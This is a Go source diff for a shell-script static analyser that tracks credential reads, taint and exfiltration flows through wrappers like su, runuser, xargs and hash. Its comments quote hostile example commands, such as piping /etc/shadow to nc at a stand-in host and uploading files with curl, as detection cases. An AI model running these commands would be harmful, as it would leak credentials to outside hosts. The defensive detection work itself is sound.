 	// literally called "{}", so the credential read vanished and no
 	// exfiltration pair formed while the upload was carried out.
 	if repl, ok := xargsPlaceholder(wrappers); ok && repl != "" {
+		// A placeholder glued to its option (`curl -d@{}`, `--data=@{}`, `-T{}`)
+		// is split into the option word and a separate operand word, so the
+		// binder still binds the option with the (unknown) file the placeholder
+		// stands for (Finding 145); the loop below then treats that operand
+		// like any other placeholder operand.
+		argvW = splitAttachedXargsPlaceholders(argvW, repl)
 		for i := range argvW {
 			if !strings.Contains(argvW[i].val, repl) {
 				continue
@@ -1926,6 +2310,16 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// only see the literal text of a known word (Findings 8/67/70). The read is
 	// an over-approximation of what the command touches, never a narrowing.
 	it.credentialOperandReads(argvW)
+	// Command shapes whose secret reads the binder cannot see: operands fed by
+	// stdin (xargs, cpio -o, pax -w, tftp), operands relative to tar -C DIR,
+	// recursive reads of a credential-bearing directory, jq's env dump
+	// (Findings 84/86/105/125/138/152).
+	it.commandSpecificSecretReads(name, argvW, wrappers, fromMvdanPos(c.Pos()))
+	// A credential FILE named by a path-bearing environment variable
+	// (`cat $KUBECONFIG`, Finding 115).
+	if len(c.Args) > 1 {
+		it.credentialEnvPathReads(c.Args[1:])
+	}
 
 	// A credential held in the environment is a secret source (Finding 7). A
 	// variable bash inherits and this program never assigns is an environment
@@ -1942,6 +2336,22 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// of treating the literal "." as one exact file.
 	it.markRootOperands(argvW)
 
+	// A wrapper named through a variable (`X=command; $X cat …`, `X=env; $X
+	// cat …`) is a wrapper the pre-expansion peel could not see, so its own
+	// option and environment-assignment words are still in argv. Rather than
+	// bind the payload as if the wrapper's row were the whole command — which
+	// let `command` swallow it as a pure builtin and `env` bind it as a bare
+	// ProcSpawn — degrade the invocation to ⊤ (Finding 17).
+	if nameOK && len(wrappers) == 0 && (wrapperSpecs[name] != nil || commandStringWrappers[name]) {
+		if _, lit := literalOf(rest[0]); !lit {
+			e := it.markTopEffect("wrapper named through a variable")
+			it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(fromMvdanPos(c.Pos()), it.prog.File)})
+			it.setStatus(name)
+			it.stdout, it.stdoutKnown = "", false
+			return
+		}
+	}
+
 	// 4. Build the normalized invocation handed to the binding layer.
 	pos := fromMvdanPos(c.Pos())
 	var nameWord *Word
@@ -1953,10 +2363,23 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	cmd := &Command{Pos: pos, Name: name, NameWord: nameWord, Wrappers: wrappers, Assigns: assigns, StdinTaint: it.stdinTaint, Redirs: it.cmdRedirs}
 	argv := make([]string, 0, len(argvW))
 	for _, a := range argvW {
-		cmd.Args = append(cmd.Args, &Word{Value: a.val, Literal: a.lit, Taint: a.taint, Pos: a.pos, Dir: a.dir, Root: a.root, FromXargs: a.fromXargs})
+		cmd.Args = append(cmd.Args, &Word{Value: a.val, Literal: a.lit, Taint: a.taint, Pos: a.pos, Dir: a.dir, Root: a.root, FromXargs: a.fromXargs, FromProcSubst: a.fromProcSubst})
 		argv = append(argv, a.val)
 	}
 	it.addCmd(cmd)
+	// A hook-bearing git subcommand whose repository is relocated (--git-dir,
+	// -C, $GIT_DIR, or a `cd`) runs the hooks of that repository (Finding 69).
+	it.gitHooksEffect(name, cmd)
+	// sed's script operands may run commands (`e`, `s///e`): a non-literal one
+	// is ⊤, a literal one's commands are analysed (Findings 102/132).
+	var operandWords []*syntax.Word
+	if len(rest) > 1 {
+		operandWords = rest[1:]
+	}
+	it.sedScriptEffects(name, cmd, argv, operandWords)
+	// Operands the knowledge base lowers as CodeExec over a command text are
+	// analysed as the commands they are (Finding 132).
+	it.commandOperandPayloads(name, cmd, argv)
 
 	// Finding 2: a command-string wrapper carries its payload as a shell
 	// command line rather than as argv words (`su -c CMD`, `script -c CMD`,
@@ -1974,11 +2397,26 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// 5. No command word.
 	if len(rest) == 0 {
 		if len(wrappers) > 0 && !stringPayload {
-			// The wrapper consumed its whole argument list (env -S '<cmd>',
-			// sudo -i, timeout 5, bare env/xargs, …), leaving no effective
-			// command. Degrade to ⊤ rather than fail open to an empty report.
-			e := it.markTopEffect("wrapper consumed the whole command line")
-			it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: wrapperText(wrappers), Loc: sourceLoc(pos, it.prog.File)})
+			// A bare `env` prints the process environment: a whole-environment
+			// read (secret-bearing), not an unbounded execution.
+			if bareEnvDump(wrappers) {
+				e := engine.Effect{
+					Kind:       engine.KindEnvRead,
+					Target:     engine.ScopeBottom(),
+					Mode:       engine.ModeDirect,
+					Certainty:  engine.CertaintyCertain,
+					Taint:      engine.TaintOf(engine.TaintSecret),
+					Reversible: defaultReversible(engine.KindEnvRead),
+				}
+				it.effs = append(it.effs, e)
+				it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: wrapperText(wrappers), Loc: sourceLoc(pos, it.prog.File)})
+			} else {
+				// The wrapper consumed its whole argument list (env -S '<cmd>',
+				// sudo -i, timeout 5, bare xargs, …), leaving no effective
+				// command. Degrade to ⊤ rather than fail open to an empty report.
+				e := it.markTopEffect("wrapper consumed the whole command line")
+				it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: wrapperText(wrappers), Loc: sourceLoc(pos, it.prog.File)})
+			}
 			// The elevation knowledge for privilege wrappers (sudo) lives in
 			// the binding layer, so the wrapper-only call still goes through
 			// the resolver seam (sudo -i runs a root shell even without an
@@ -1999,7 +2437,20 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 		it.stdout, it.stdoutKnown = "", false
 	}
 	it.dispatch(name, nameOK, nameQuoted, argv, cmd, effStart)
-	it.stdoutTaint = outTaintOf(it.effs[effStart:], it.stdinTaint)
+	// A named environment read takes whatever provenance Σ holds for the
+	// variable (Finding 77), and a split/csplit that handled credential
+	// material marks the generated-name family it wrote (Finding 85).
+	it.promoteEnvReadTaint(effStart)
+	it.stageGeneratedPrefixes(name, nameOK, argv, effStart)
+	it.stdoutTaint = it.outTaintOf(it.effs[effStart:], it.stdinTaint)
+	// Finding 112: `history -r/-n FILE` (and `fc -R FILE`) load FILE into the
+	// in-memory history, and a later `history`/`fc -l` prints those lines, so
+	// the printing command's stdout carries the loaded file's provenance
+	// exactly as if it had read the file itself.
+	it.noteHistoryLoad(name, nameOK, argv, effStart)
+	if nameOK && historyPrints(name, argv) {
+		it.stdoutTaint = it.stdoutTaint.Join(it.state.HistoryTaint)
+	}
 	// A command's output can also be the data it was handed: `printf '%s' "$x"`
 	// writes its argument, and that argument's provenance must reach the next
 	// pipeline stage (Finding 63's `printf … | curl -d @-` spelling). Joining the
@@ -2015,6 +2466,134 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// credential-shaped environment variable (x=$GITHUB_TOKEN; curl -d "$x") is
 	// secret even when no secret-read effect sits in this statement (Finding 7).
 	it.taintEgressWithSecret(effStart, it.operandTaint(cmd))
+}
+
+// previewPrefixAssigns binds the assignments prefixing a command word (and the
+// environment a wrapper donates) for the redirection walk that precedes the
+// command, without emitting effects — execCall reports the EnvWrite effects.
+// It returns the snapshots restoreVars needs afterwards.
+func (it *interp) previewPrefixAssigns(cmd syntax.Command) []savedVar {
+	call, ok := cmd.(*syntax.CallExpr)
+	if !ok || len(call.Args) == 0 {
+		return nil
+	}
+	var restore []savedVar
+	for _, a := range call.Assigns {
+		if a == nil || a.Name == nil || a.Value == nil {
+			continue
+		}
+		val, known, taint := it.expandLiteral(a.Value)
+		taint = taint.Join(it.envCredentialTaint(a.Value))
+		name := a.Name.Value
+		restore = append(restore, it.snapshotVar(name))
+		it.bindAssignValue(name, a, val, known, taint)
+	}
+	_, wEnv, _ := it.norm.unwrap(call.Args)
+	for _, we := range wEnv {
+		if we.Value == nil {
+			continue
+		}
+		restore = append(restore, it.snapshotVar(we.Name))
+		if we.Value.Literal {
+			it.state.SetKnown(we.Name, we.Value.Value, engine.TaintBottom())
+		} else {
+			it.state.SetUnknown(we.Name, we.Value.Taint)
+		}
+	}
+	return restore
+}
+
+// savedVar is one variable as it stood before a command-prefix assignment
+// rebound it (Finding 114): its name, its previous value (valid when had) and
+// whether it was set at all.
+type savedVar struct {
+	name string
+	prev Var
+	had  bool
+}
+
+// snapshotVar records name's current state in Σ for a later restoreVars.
+func (it *interp) snapshotVar(name string) savedVar {
+	sv := savedVar{name: name}
+	if v := it.state.Get(name); v != nil {
+		sv.prev, sv.had = *v, true
+	}
+	return sv
+}
+
+// restoreVars puts every snapshotted variable back exactly as it stood: a
+// variable the prefix assignment created is removed again (bash's `VAR=x cmd`
+// leaves the shell's VAR untouched), a variable it rebound gets its previous
+// value, taint and attributes back.
+func (it *interp) restoreVars(sv []savedVar) {
+	if len(sv) == 0 {
+		return
+	}
+	for _, s := range sv {
+		if !s.had {
+			delete(it.state.Vars, s.name)
+			continue
+		}
+		v := it.state.Vars[s.name]
+		if v == nil {
+			v = &Var{}
+			it.state.Vars[s.name] = v
+		}
+		*v = s.prev
+	}
+}
+
+// assignTarget resolves a nameref chain to the variable an assignment really
+// writes: `declare -n ref=X; ref=$(…)` assigns X (Finding 88). The walk is
+// bounded so a cyclic nameref cannot spin.
+func (it *interp) assignTarget(name string) string {
+	for i := 0; i < 8; i++ {
+		v := it.state.Get(name)
+		if v == nil || v.Ref == "" || v.Ref == name {
+			return name
+		}
+		name = v.Ref
+	}
+	return name
+}
+
+// bindAssignValue applies an assignment's value to Σ: the array/index forms are
+// unknown, `+=` appends to the existing value, a known value is stored, and
+// an integer-attributed variable turns the assignment into unevaluated
+// arithmetic. The target is the nameref's pointee when the name is a nameref.
+func (it *interp) bindAssignValue(name string, a *syntax.Assign, val string, known bool, taint engine.Taint) {
+	name = it.assignTarget(name)
+	assumed := it.wordAssumed(a.Value)
+	switch {
+	case a.Array != nil || a.Index != nil:
+		it.state.SetUnknown(name, taint)
+	case a.Append:
+		// name+=value appends to the existing value: the previous provenance
+		// is part of the result whether or not the previous text is known
+		// (Finding 88: `S+=x` on an unknown-but-secret S kept only x's ⊥).
+		prev := it.state.Get(name)
+		if prev != nil && prev.Set {
+			taint = taint.Join(prev.Taint)
+		}
+		if prev != nil && prev.Set && prev.Known {
+			assumed = assumed || prev.Assumed
+			it.state.SetKnown(name, prev.Value+val, taint)
+		} else if prev != nil && prev.Set {
+			it.state.SetUnknown(name, taint)
+		} else {
+			it.state.SetKnown(name, val, taint)
+		}
+	case known:
+		if prev := it.state.Get(name); prev != nil && prev.Int {
+			// `declare -i x; x=1+1` — the assignment is arithmetic.
+			it.state.SetUnknown(name, taint)
+		} else {
+			it.state.SetKnown(name, val, taint)
+		}
+	default:
+		it.state.SetUnknown(name, taint)
+	}
+	it.state.markAssumed(name, assumed)
 }
 
 // taintEgressWithSecret joins the secret label onto a statement's bottom-tainted
@@ -2158,7 +2737,7 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 	// and when an earlier `alias`/`unalias` operand was not statically known the
 	// table itself is unbounded, so the invocation degrades to ⊤ instead of
 	// trusting a body that may no longer be declared.
-	if !external && !nameQuoted {
+	if !external && !nameQuoted && it.state.ExpandAliases {
 		for depth := 0; depth < maxAliasDepth; depth++ {
 			body, ok := it.state.Aliases[name]
 			if !ok {
@@ -2223,14 +2802,42 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 			it.dispatch(pl.Cmd.Name, true, false, pArgs, pl.Cmd, len(it.effs))
 		}
 		it.findDepth--
+		// find's own output is the list of matched paths: with one literal root
+		// and one literal -name/-iname pattern every match is root/pattern, so
+		// a following `| xargs cat` resolves its items to that file (Finding
+		// 84) instead of reading nothing.
+		if out, ok := findStdout(cmd.Args); ok {
+			it.stdout, it.stdoutKnown = out, true
+		}
 	}
 
-	// shell functions declared by the program
-	if fd := it.funcRaw[name]; fd != nil && !external {
-		it.callFunc(fd, argv, cmd)
-		// A user function's exit status is the body's last status; keying it on
-		// the (possibly builtin-matching) name would be wrong, so leave whatever
-		// the body computed (unknown for a body that computes none).
+	// shell functions declared by the program — but only definitions that have
+	// actually executed. `state.Funcs` is the executable table `execFuncDecl`
+	// fills in execution order; `funcRaw` holds every body in the file and is
+	// only the storage a call reads. Resolving straight from funcRaw let a dead
+	// definition (`if false; then curl() { :; }; fi`, a subshell, a definition
+	// after the call, or one removed by `unset -f`) shadow the real command
+	// (Finding 4).
+	if fn := it.state.Funcs[name]; fn != nil && !external {
+		if fd := it.funcRaw[name]; fd != nil {
+			it.callFunc(fd, argv, cmd)
+			// A user function's exit status is the body's last status; keying it
+			// on the (possibly builtin-matching) name would be wrong, so leave
+			// whatever the body computed (unknown for a body that computes none).
+			return nil
+		}
+	}
+
+	// Implicit-shell wrappers: with no command of their own and standard input
+	// fed by a pipe/heredoc/redirect, they start a shell that reads the commands
+	// from stdin (`echo '…' | sudo su -`, `… | script -q /dev/null`,
+	// `… | chroot /mnt`, `… | newgrp docker`, `… | switch_root /mnt /bin/sh`).
+	// That is code execution the analysis cannot bound, so it degrades to ⊤
+	// (Finding 9); the wrapper's own PrivEsc/FSWrite row still binds below.
+	if it.stdinFed && implicitShellStdin(wrapperName(name), argv) {
+		e := it.markTopEffectFlow("wrapper runs a shell reading standard input", it.sinkFlowRole(cmd))
+		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(cmd.Pos, it.prog.File)})
+		it.setStatus(name)
 		return nil
 	}
 
@@ -2260,11 +2867,25 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: commandBase(name), Loc: sourceLoc(cmd.Pos, it.prog.File)})
 		it.elevateWrappers(cmd, effStart)
 		it.setStatus(name)
-		return nil
+		// The deferred-execution clients (at/batch/crontab) also carry their
+		// own Persist effect, which the knowledge base's row declares; let the
+		// binding flow run so the report keeps it beside the ⊤ (Findings 8/53).
+		if !deferredExecutionClient(commandBase(name)) {
+			return nil
+		}
 	}
 
 	// builtins that mutate Σ
-	it.builtinState(name, argv)
+	it.builtinState(name, argv, cmd)
+	// `fc` without -l opens an editor ($FCEDIT, $EDITOR, emacs) on the selected
+	// history commands and re-executes them: the editor and the replayed
+	// commands are code the invocation does not show, so the form degrades to
+	// ⊤ (Finding 75). The binding flow still runs, so the knowledge-base row's
+	// own effects stay in the report beside it.
+	if name == "fc" && !fcListsHistory(argv) && !fcNamesEditor(argv) {
+		e := it.markTopEffect("fc opens an editor and re-executes history commands")
+		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(cmd.Pos, it.prog.File)})
+	}
 	// value-assigning builtins whose target variable the state emitter above does
 	// not model (mapfile/readarray, printf -v): a credential read into the
 	// variable must keep its provenance, or the sink that uploads it is
@@ -2283,7 +2904,11 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 	// builtins that execute code supplied at run time. `trap` executes its
 	// ACTION only when one is registered; the bare listing/query forms
 	// (`trap`, `trap -p`, `trap - SIG`) carry no action and execute nothing.
-	if isCodeExecBuiltin(name) && (name != "trap" || trapHasAction(argv)) {
+	// An ACTION the analysis could not resolve (`trap "$A" EXIT` with $A read
+	// from a file) expands to an empty word but is an action all the same, so
+	// the word's literalness — not only its expanded text — decides (Finding
+	// 93).
+	if isCodeExecBuiltin(name) && (name != "trap" || trapRegistersAction(argv, cmd.Args)) {
 		e := it.markTopEffectFlow("code-executing builtin "+strconv.Quote(name), it.sinkFlowRole(cmd))
 		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(cmd.Pos, it.prog.File)})
 		// A privilege wrapper over a code-executing builtin (`sudo eval …`)
@@ -2327,28 +2952,44 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 	// knowledge-base row of the name (Finding 76). A binding whose path (or
 	// whose name) the analysis could not resolve leaves the invocation
 	// unbounded, so it degrades to ⊤ instead of asserting a narrow effect set.
-	if !external {
-		if it.hashOpaque {
-			why := it.hashOpaqueWhy
-			if why == "" {
-				why = "name resolution unbound after a dynamic hash -p"
-			}
-			e := it.markTopEffectFlow(why, it.sinkFlowRole(cmd))
+	// The check is deliberately not restricted to unwrapped calls: `command`
+	// still resolves the inner name through the shell's command lookup, and a
+	// hash-table spelling of PATH rebinding must not escape the ⊤ merely
+	// because the call is wrapped (Finding 51a). A path in one of the fixed
+	// system directories (the same set `pathRebinds` trusts) names the binary
+	// its basename is documented as, so the invocation is rebound to it.
+	if it.hashOpaque {
+		why := it.hashOpaqueWhy
+		if why == "" {
+			why = "name resolution unbound after a dynamic hash -p"
+		}
+		e := it.markTopEffectFlow(why, it.sinkFlowRole(cmd))
+		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(cmd.Pos, it.prog.File)})
+		it.elevateWrappers(cmd, effStart)
+		it.setStatus(name)
+		return nil
+	}
+	if hashed, ok := it.hashTable[name]; ok {
+		base, trusted := trustedHashPath(hashed)
+		if !trusted {
+			// A hashed name runs the bound binary, not the knowledge-base row of
+			// the name. The bound path is outside the name → binary mapping the
+			// model documents, so its effects are unknown: degrade to ⊤ rather
+			// than rebind the basename to the modelled row (Finding 51).
+			e := it.markTopEffectFlow("hashed name "+strconv.Quote(name)+" is bound to "+strconv.Quote(hashed), it.sinkFlowRole(cmd))
 			it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(cmd.Pos, it.prog.File)})
+			it.elevateWrappers(cmd, effStart)
 			it.setStatus(name)
 			return nil
 		}
-		if path, hashed := it.hashTable[name]; hashed {
-			if path == "" {
-				e := it.markTopEffectFlow("hashed name "+strconv.Quote(name)+" with an unresolvable path", it.sinkFlowRole(cmd))
-				it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(cmd.Pos, it.prog.File)})
-				it.setStatus(name)
-				return nil
-			}
-			cmd.Name = path
-			cmd.NameWord = &Word{Value: path, Literal: true, Pos: cmd.Pos}
-			name = path
-		}
+		// The bound path lies in a fixed system directory, so its basename
+		// names the binary the knowledge base documents: run that binary's
+		// effects (Finding 51). The copy keeps the wrappers, so `command cat`
+		// after `hash -p /usr/bin/rm cat` binds `command rm …`.
+		rebound := *cmd
+		rebound.Name = base
+		cmd = &rebound
+		name = base
 	}
 	// A quoted or backslash-escaped command word is never alias-expanded, so
 	// the resolution view must not carry the alias the shell would ignore.
@@ -2370,11 +3011,43 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 // access) or was fed on stdin, and network responses it received are
 // attacker-influenced. Keeping the join per-command — and not per-script — is
 // what makes an egress pairing a real data flow rather than mere co-occurrence.
-func outTaintOf(effs []engine.Effect, stdinTaint engine.Taint) engine.Taint {
+// outTaintOf folds the provenance of a command's effects into the taint of what
+// it writes to standard output: what a command read (or was fed) is what the
+// next pipeline stage receives. stdinTaint is the provenance of the command's
+// own input, joined first.
+// noteHistoryLoad records in Σ the provenance of the history file a statement
+// loads (`history -r FILE`, `history -n FILE`, `fc -R FILE`), taken from the
+// read the statement's own effects report, and forgets it on `history -c`
+// (Finding 112).
+func (it *interp) noteHistoryLoad(name string, nameOK bool, argv []string, effStart int) {
+	if !nameOK {
+		return
+	}
+	switch {
+	case historyClears(name, argv):
+		it.state.HistoryTaint = engine.TaintBottom()
+	case historyLoads(name, argv):
+		it.state.HistoryTaint = it.state.HistoryTaint.Join(it.outTaintOf(it.effs[effStart:], engine.TaintBottom()))
+	}
+}
+
+func (it *interp) outTaintOf(effs []engine.Effect, stdinTaint engine.Taint) engine.Taint {
 	t := stdinTaint
 	for _, e := range effs {
 		switch e.Kind {
 		case engine.KindFSRead:
+			t = t.Join(e.Taint)
+			for _, tg := range e.Target.Targets() {
+				if engine.SecretPath(tg) {
+					t = t.Join(engine.TaintOf(engine.TaintSecret))
+				}
+			}
+		case engine.KindFSWrite:
+			// An archive or a converted copy the command wrote from credential
+			// material (`tar czf /tmp/x /etc/shadow`, `7z a -so x.gz SECRET`,
+			// `cpio -o`) carries that material when the write target is
+			// standard output, so the output is secret-bearing exactly as the
+			// read was (Findings 125/126).
 			t = t.Join(e.Taint)
 			for _, tg := range e.Target.Targets() {
 				if engine.SecretPath(tg) {
@@ -2393,11 +3066,39 @@ func outTaintOf(effs []engine.Effect, stdinTaint engine.Taint) engine.Taint {
 			if engine.IsSecretRead(e) {
 				t = t.Join(engine.TaintOf(engine.TaintSecret))
 			}
+			// The variable's provenance in Σ is the other source of the label:
+			// `export F=$(cat key); printenv F` reads F, whose value Σ knows to
+			// be secret although the name F is not credential-shaped (Finding
+			// 77).
+			for _, name := range e.Target.Targets() {
+				if v := it.state.Get(name); v != nil && v.Set && !v.Taint.IsTop() && v.Taint.Contains(engine.TaintSecret) {
+					t = t.Join(engine.TaintOf(engine.TaintSecret))
+				}
+			}
 		case engine.KindNetIngress:
 			t = t.Join(engine.TaintOf(engine.TaintUntrusted))
 		}
 	}
 	return t
+}
+
+// promoteEnvReadTaint joins the provenance Σ holds for a named variable onto
+// the EnvRead effects a statement emitted for it: `export F=$(cat key); printenv
+// F` reports EnvRead[F] through the binder with no taint of its own, while Σ
+// knows F holds the key. The label makes the read a secret source (IsSecretRead)
+// and the egress that carries it a sink (Finding 77).
+func (it *interp) promoteEnvReadTaint(effStart int) {
+	for i := effStart; i < len(it.effs); i++ {
+		e := &it.effs[i]
+		if e.Kind != engine.KindEnvRead {
+			continue
+		}
+		for _, name := range e.Target.Targets() {
+			if v := it.state.Get(name); v != nil && v.Set && !v.Taint.IsTop() && v.Taint.Contains(engine.TaintSecret) {
+				e.Taint = e.Taint.Join(engine.TaintOf(engine.TaintSecret))
+			}
+		}
+	}
 }
 
 // setStatus records the exit status of a command when it is statically known.
@@ -2599,6 +3300,12 @@ func (it *interp) expandAliasBody(body string, cmd *Command) (string, []string, 
 // models the operand as a bare ProcSpawn, and that bounded spawn must never be
 // the whole report for a line that runs an arbitrary command.
 func (it *interp) commandStringPayload(name string, nameOK bool, argv []string, cmd *Command) bool {
+	if nameOK {
+		// A wrapper written with a path prefix or escaping names the same
+		// program (`/usr/bin/su -c …`), so the table lookup uses the reduced
+		// name while the report keeps the original spelling in the position.
+		name = wrapperName(name)
+	}
 	var text string
 	var literal, present bool
 	if nameOK && commandStringWrappers[name] {
@@ -2619,7 +3326,11 @@ func (it *interp) commandStringPayload(name string, nameOK bool, argv []string, 
 		}
 	}
 	if !present {
-		return false
+		// No -c command string: runuser/su/script may still name their payload
+		// as positional words (`runuser -u root -- cat …`, `su root cat …`,
+		// `script FILE cat …`), which must be analysed as the invocation the
+		// wrapper performs (Finding 7).
+		return it.positionalWrapperPayload(name, nameOK, argv, cmd)
 	}
 	loc := sourceLoc(cmd.Pos, it.prog.File)
 	atom := engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: loc}
@@ -2635,6 +3346,45 @@ func (it *interp) commandStringPayload(name string, nameOK bool, argv []string, 
 		pArgs = append(pArgs, w.Value)
 	}
 	it.dispatch(payload.Name, true, false, pArgs, payload, len(it.effs))
+	return true
+}
+
+// positionalWrapperPayload analyses the argv-word payload of a wrapper whose
+// positional form names the command it runs (runuser, su, script, switch_root;
+// Finding 7). The payload is the words after the wrapper's own options and
+// fixed positionals; it is dispatched as the invocation it performs, so
+// `runuser -u root -- cat /etc/shadow | nc evil 1` reports the read and the
+// exfiltration pair instead of a bare ProcSpawn. A payload whose command word
+// is not statically known degrades to ⊤ through dispatch's dynamic-name path.
+func (it *interp) positionalWrapperPayload(name string, nameOK bool, argv []string, cmd *Command) bool {
+	if !nameOK || cmd == nil {
+		return false
+	}
+	spec, ok := wrapperPositionalPayload[name]
+	if !ok {
+		return false
+	}
+	i := wrapperPositionalStart(spec, argv)
+	if i >= len(argv) || i >= len(cmd.Args) {
+		return false
+	}
+	words := cmd.Args[i:]
+	nameWord := words[0]
+	if nameWord == nil || nameWord.Value == "" {
+		return false
+	}
+	payload := &Command{
+		Pos:        cmd.Pos,
+		Name:       nameWord.Value,
+		NameWord:   nameWord,
+		Args:       words[1:],
+		StdinTaint: cmd.StdinTaint,
+	}
+	pArgs := make([]string, 0, len(words)-1)
+	for _, w := range words[1:] {
+		pArgs = append(pArgs, w.Value)
+	}
+	it.dispatch(payload.Name, nameWord.Literal, false, pArgs, payload, len(it.effs))
 	return true
 }
 
@@ -2676,6 +3426,109 @@ var wrapperCommandStringOpts = map[string]map[string]bool{
 	"runuser": {"-c": true, "--command": true},
 	"script":  {"-c": true, "--command": true},
 	"flock":   {"-c": true, "--command": true},
+}
+
+// implicitShellWrappers are the wrappers whose command-less form starts a
+// shell that reads commands from standard input: su/runuser (an interactive or
+// login shell), chroot (${SHELL} -i), script (a pty running the shell), newgrp
+// (a new shell execution environment) and switch_root (NEW_INIT is typically a
+// shell). With a payload of their own (`su root cmd`, `chroot /mnt cmd`,
+// `script FILE cmd`) the payload is analysed instead, so only the payload-less
+// form is an implicit shell.
+var implicitShellWrappers = map[string]wrapperPositionalSpec{
+	"su":          {fixed: 1, valueOpts: optSet("-s", "--shell", "-w", "--whitelist-environment")},
+	"runuser":     {fixed: 1, fixedUnless: optSet("-u", "--user"), valueOpts: optSet("-u", "--user", "-g", "--group", "-G", "--supp-group", "-s", "--shell")},
+	"chroot":      {fixed: 1, valueOpts: optSet("-u", "--user", "-g", "--group", "-G", "--supp-group")},
+	"script":      {fixed: 1, valueOpts: optSet("-f", "--log-file", "-e", "--return", "-q", "--quiet", "-t", "--timing", "-a", "--append", "-O", "--log-out", "-I", "--log-in", "-T", "--log-io")},
+	"newgrp":      {fixed: 1},
+	"switch_root": {fixed: 2, valueOpts: optSet("-c", "--console")},
+}
+
+// implicitShellStdin reports whether name is a wrapper whose payload-less form
+// runs a shell reading standard input. A `-c` command string is the analysed
+// command-string form, and a positional payload (`su root cmd`) is analysed as
+// the invocation it performs, so neither is an implicit shell.
+func implicitShellStdin(name string, argv []string) bool {
+	spec, ok := implicitShellWrappers[name]
+	if !ok {
+		return false
+	}
+	for _, v := range argv {
+		if v == "-c" || v == "--command" || v == "--session-command" {
+			return false
+		}
+	}
+	return wrapperPositionalStart(spec, argv) >= len(argv)
+}
+
+// wrapperPositionalSpec names, per command-string wrapper, the shape of its
+// *positional* payload: the fixed words before the command (`su USER CMD`,
+// `script FILE CMD`, `switch_root NEW_ROOT NEW_INIT`) and the options that
+// consume a value. A wrapper's positional form passes the remaining words to a
+// shell or execs them directly (man su: "additional arguments … are passed to
+// the shell"; man runuser/script), so the payload is the invocation the line
+// performs and must be analysed rather than bound as a bare ProcSpawn
+// (Finding 7).
+type wrapperPositionalSpec struct {
+	fixed     int
+	valueOpts map[string]bool
+	// fixedUnless names options whose presence supplies the fixed positional's
+	// value, so the positional is not consumed again (`runuser -u root CMD`
+	// takes root from -u, while `runuser root CMD` takes it positionally).
+	fixedUnless map[string]bool
+}
+
+var wrapperPositionalPayload = map[string]wrapperPositionalSpec{
+	"runuser": {fixed: 1, fixedUnless: optSet("-u", "--user"),
+		valueOpts: optSet("-u", "--user", "-g", "--group", "-G", "--supp-group",
+			"-s", "--shell", "-w", "--whitelist-environment", "-t", "--timeout")},
+	"su": {fixed: 1, valueOpts: optSet("-s", "--shell", "-w", "--whitelist-environment",
+		"-g", "--group", "-G", "--supp-group", "-R", "--chroot")},
+	"script": {fixed: 1, valueOpts: optSet("-f", "--log-file", "-e", "--return",
+		"-q", "--quiet", "-t", "--timing", "-a", "--append", "-O", "--log-out",
+		"-I", "--log-in", "-T", "--log-io")},
+	"switch_root": {fixed: 2, valueOpts: optSet("-c", "--console")},
+}
+
+// wrapperPositionalStart returns the argv index of the positional payload's
+// first word: the wrapper's own options (and their values) and its fixed
+// positional words are consumed, and a `--` terminator is skipped. A `-` word
+// is su's login flag, not a positional.
+func wrapperPositionalStart(spec wrapperPositionalSpec, argv []string) int {
+	i := 0
+	fixedSupplied := false
+	for i < len(argv) {
+		v := argv[i]
+		if v == "--" || v == "-" {
+			i++
+			continue
+		}
+		if len(v) > 1 && v[0] == '-' {
+			name, attached := v, false
+			if k := strings.IndexByte(v, '='); k > 0 && strings.HasPrefix(v, "--") {
+				name, attached = v[:k], true
+			}
+			if spec.fixedUnless[name] {
+				fixedSupplied = true
+			}
+			if spec.valueOpts[name] && !attached {
+				i += 2
+			} else {
+				i++
+			}
+			continue
+		}
+		break
+	}
+	if !fixedSupplied {
+		for j := 0; j < spec.fixed && i < len(argv); j++ {
+			i++
+		}
+	}
+	if i < len(argv) && argv[i] == "--" {
+		i++
+	}
+	return i
 }
 
 // wrapperCommandString locates the payload string of a command-string wrapper
@@ -2856,6 +3709,27 @@ func pathRebinds(known bool, val string, appendAssign bool) bool {
 	return !systemPathDirs[path.Clean(first)]
 }
 
+// trustedHashPath reports whether a `hash -p PATH NAME` binding pins NAME to a
+// binary the knowledge base documents. Only an absolute path whose directory is
+// one of the fixed system directories qualifies — the same set pathRebinds
+// trusts for a PATH entry — because only there does the basename name the
+// documented binary rather than a caller-placed file (Finding 51). The second
+// result is that basename.
+func trustedHashPath(p string) (string, bool) {
+	if p == "" || !strings.HasPrefix(p, "/") {
+		return "", false
+	}
+	clean := path.Clean(p)
+	if !systemPathDirs[path.Dir(clean)] {
+		return "", false
+	}
+	base := path.Base(clean)
+	if base == "" || base == "/" || base == "." {
+		return "", false
+	}
+	return base, true
+}
+
 // resolutionAssign applies the resolution-state half of a variable assignment.
 // PATH selects which binary a command word resolves to and BASH_CMDS *is* the
 // command-hash table, so an assignment to either changes what a later command
